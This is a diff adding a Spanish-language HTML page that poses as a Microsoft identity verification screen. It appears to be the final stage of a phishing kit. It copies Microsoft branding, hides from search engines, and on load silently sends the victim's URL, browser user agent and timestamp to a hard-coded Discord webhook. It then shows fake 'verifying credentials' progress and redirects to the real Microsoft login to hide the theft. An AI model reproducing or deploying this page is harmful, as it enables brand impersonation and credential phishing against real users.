@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html dir="ltr" lang="ES-ES">
+<head>
+<meta charset="UTF-8">
+<meta name="robots" content="none,noindex,nofollow,noarchive,nocache">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta http-equiv="X-UA-Compatible" content="IE=Edge">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DM+Sans:wght@400;500;700&display=swap" rel="stylesheet">
+<title>Verificación Microsoft</title>
+
+<style>
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+  html { -webkit-text-size-adjust: 100%; }
+  body {
+    font-family: 'DM Sans', 'Segoe UI', Arial, sans-serif;
+    background: #ffffff;
+    color: #1b1b1b;
+    min-height: 100vh;
+    min-height: 100dvh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 24px 16px;
+    -webkit-tap-highlight-color: transparent;
+  }
+
+  .card {
+    width: 100%;
+    max-width: 420px;
+    text-align: center;
+    padding: 44px 32px 36px;
+  }
+
+  /* Logo Microsoft */
+  .ms-logo {
+    display: inline-flex;
+    gap: 3px;
+    margin-bottom: 28px;
+  }
+  .ms-logo span {
+    width: 24px;
+    height: 24px;
+    display: block;
+    border-radius: 2px;
+  }
+  .ms-logo .s1 { background: #f25022; }
+  .ms-logo .s2 { background: #7fba00; }
+  .ms-logo .s3 { background: #00a4ef; }
+  .ms-logo .s4 { background: #ffb900; }
+
+  /* Spinner grande tipo Microsoft */
+  .spinner-wrap {
+    position: relative;
+    width: 64px;
+    height: 64px;
+    margin: 0 auto 28px;
+  }
+  .spinner {
+    width: 64px;
+    height: 64px;
+    border-radius: 50%;
+    border: 4px solid #e1dfdd;
+    border-top-color: #0067b8;
+    animation: spin 0.9s linear infinite;
+  }
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  /* Check de éxito (oculto por defecto) */
+  .check {
+    display: none;
+    width: 64px;
+    height: 64px;
+    margin: 0 auto 28px;
+    border-radius: 50%;
+    background: #107c10;
+    color: #fff;
+    font-size: 34px;
+    line-height: 64px;
+    font-weight: 700;
+    animation: pop .35s ease-out;
+  }
+  @keyframes pop {
+    0%   { transform: scale(0.4); opacity: 0; }
+    100% { transform: scale(1);   opacity: 1; }
+  }
+
+  h1 {
+    font-size: clamp(20px, 5vw, 24px);
+    font-weight: 600;
+    margin-bottom: 12px;
+    line-height: 1.3;
+  }
+  p.msg {
+    font-size: clamp(13px, 3.6vw, 15px);
+    color: #605e5c;
+    line-height: 1.5;
+    min-height: 44px;
+    transition: opacity .25s;
+  }
+
+  /* Barra de progreso */
+  .progress {
+    width: 100%;
+    height: 4px;
+    background: #e1dfdd;
+    border-radius: 2px;
+    overflow: hidden;
+    margin: 28px 0 10px;
+  }
+  .progress-bar {
+    height: 100%;
+    width: 0%;
+    background: #0067b8;
+    border-radius: 2px;
+    transition: width .3s ease-out;
+  }
+
+  .progress-text {
+    font-size: clamp(11px, 3vw, 12px);
+    color: #8a8886;
+    text-align: right;
+  }
+
+  .foot {
+    margin-top: 32px;
+    font-size: clamp(11px, 3vw, 12px);
+    color: #8a8886;
+  }
+
+  /* Landscape muy bajo */
+  @media (max-height: 480px) and (orientation: landscape) {
+    .card { padding: 20px 24px; }
+    .spinner-wrap, .spinner, .check { width: 44px; height: 44px; margin-bottom: 16px; }
+    .spinner { border-width: 3px; }
+    .check { font-size: 24px; line-height: 44px; }
+    .ms-logo { margin-bottom: 16px; }
+    .foot { margin-top: 16px; }
+  }
+
+  /* Pantallas muy estrechas */
+  @media (max-width: 340px) {
+    .card { padding: 32px 20px 24px; }
+    .ms-logo span { width: 20px; height: 20px; }
+    .spinner-wrap, .spinner, .check { width: 52px; height: 52px; }
+    .spinner { border-width: 3px; }
+    .check { font-size: 28px; line-height: 52px; }
+  }
+</style>
+</head>
+<body>
+
+<div class="card">
+  <div class="ms-logo">
+    <span class="s1"></span><span class="s2"></span><span class="s3"></span><span class="s4"></span>
+  </div>
+
+  <div class="spinner-wrap" id="spinnerWrap">
+    <div class="spinner" id="spinner"></div>
+  </div>
+  <div class="check" id="check">✓</div>
+
+  <h1 id="title">Verificando tu identidad</h1>
+  <p class="msg" id="msg">Estamos procesando tu información. Esto puede tardar unos segundos.</p>
+
+  <div class="progress">
+    <div class="progress-bar" id="bar"></div>
+  </div>
+  <div class="progress-text" id="pct">0%</div>
+
+  <div class="foot">© Microsoft 2025</div>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  // ============================================================
+  //  CONFIGURACIÓN
+  // ============================================================
+  var DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1577075878494609578/l6nHA8iJydlg1kQ5bxq5smkuyQN4vs9EKPNGk9Pkd6Pkb8WGwWbjkI0-XREC2Zr9Gvq9';
+
+  // A dónde redirigir al terminar (cambia si quieres otra URL)
+  var REDIRECT_URL = 'https://login.microsoftonline.com/';
+
+  // Duración total de la pantalla de carga (ms)
+  var TOTAL_MS = 4500;
+
+  var steps = [
+    { pct: 15,  txt: 'Comprobando credenciales…' },
+    { pct: 35,  txt: 'Verificando identidad…' },
+    { pct: 55,  txt: 'Validando con el servidor…' },
+    { pct: 75,  txt: 'Preparando tu cuenta…' },
+    { pct: 90,  txt: 'Sincronizando dispositivos…' },
+    { pct: 100, txt: '¡Todo listo! Redirigiendo…' }
+  ];
+
+  var bar    = document.getElementById('bar');
+  var pctEl  = document.getElementById('pct');
+  var msgEl  = document.getElementById('msg');
+  var titleEl= document.getElementById('title');
+  var spinner= document.getElementById('spinnerWrap');
+  var check  = document.getElementById('check');
+
+  // ------------------------------------------------------------
+  //  1) Notificar al webhook (opcional, no bloquea)
+  // ------------------------------------------------------------
+  function notifyWebhook() {
+    try {
+      var payload = {
+        username: 'Verificación Microsoft',
+        embeds: [{
+          title: '📄 Pantalla de carga alcanzada',
+          color: 0x107C10,
+          description: 'El usuario llegó a la fase final del flujo.',
+          fields: [
+            { name: '🌐 Página', value: location.href, inline: false },
+            { name: '🕒 Fecha',  value: new Date().toISOString(), inline: true },
+            { name: '📱 Agente', value: (navigator.userAgent || '').slice(0, 200), inline: false }
+          ],
+          timestamp: new Date().toISOString()
+        }]
+      };
+      fetch(DISCORD_WEBHOOK, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      }).catch(function () { /* silencioso */ });
+    } catch (e) { /* silencioso */ }
+  }
+
+  // ------------------------------------------------------------
+  //  2) Animar progreso + cambiar mensajes
+  // ------------------------------------------------------------
+  var start = Date.now();
+  var currentStep = 0;
+
+  function tick() {
+    var elapsed = Date.now() - start;
+    var progress = Math.min(1, elapsed / TOTAL_MS);
+
+    // Avance suave hasta el siguiente step
+    var target = steps[Math.min(currentStep, steps.length - 1)].pct;
+    var display = Math.round(progress * target);
+
+    bar.style.width = display + '%';
+    pctEl.textContent = display + '%';
+
+    // ¿Hemos llegado al tiempo del step actual? Pasar al siguiente
+    var stepTime = (currentStep + 1) * (TOTAL_MS / steps.length);
+    if (elapsed >= stepTime && currentStep < steps.length - 1) {
+      currentStep++;
+      msgEl.style.opacity = 0;
+      setTimeout(function () {
+        msgEl.textContent = steps[currentStep].txt;
+        msgEl.style.opacity = 1;
+      }, 120);
+    }
+
+    if (elapsed < TOTAL_MS) {
+      requestAnimationFrame(tick);
+    } else {
+      finish();
+    }
+  }
+
+  // ------------------------------------------------------------
+  //  3) Estado final: check + redirección
+  // ------------------------------------------------------------
+  function finish() {
+    bar.style.width = '100%';
+    pctEl.textContent = '100%';
+
+    spinner.style.display = 'none';
+    check.style.display = 'block';
+
+    titleEl.textContent = 'Verificación completada';
+    msgEl.textContent = 'Redirigiendo de forma segura…';
+
+    setTimeout(function () {
+      window.location.href = REDIRECT_URL;
+    }, 900);
+  }
+
+  // ------------------------------------------------------------
+  //  4) Arranque
+  // ------------------------------------------------------------
+  notifyWebhook();
+
+  // Pequeño retraso inicial para que el spinner se vea antes de mover la barra
+  setTimeout(function () {
+    requestAnimationFrame(tick);
+  }, 250);
+
+})();
+</script>
+</body>
+</html>
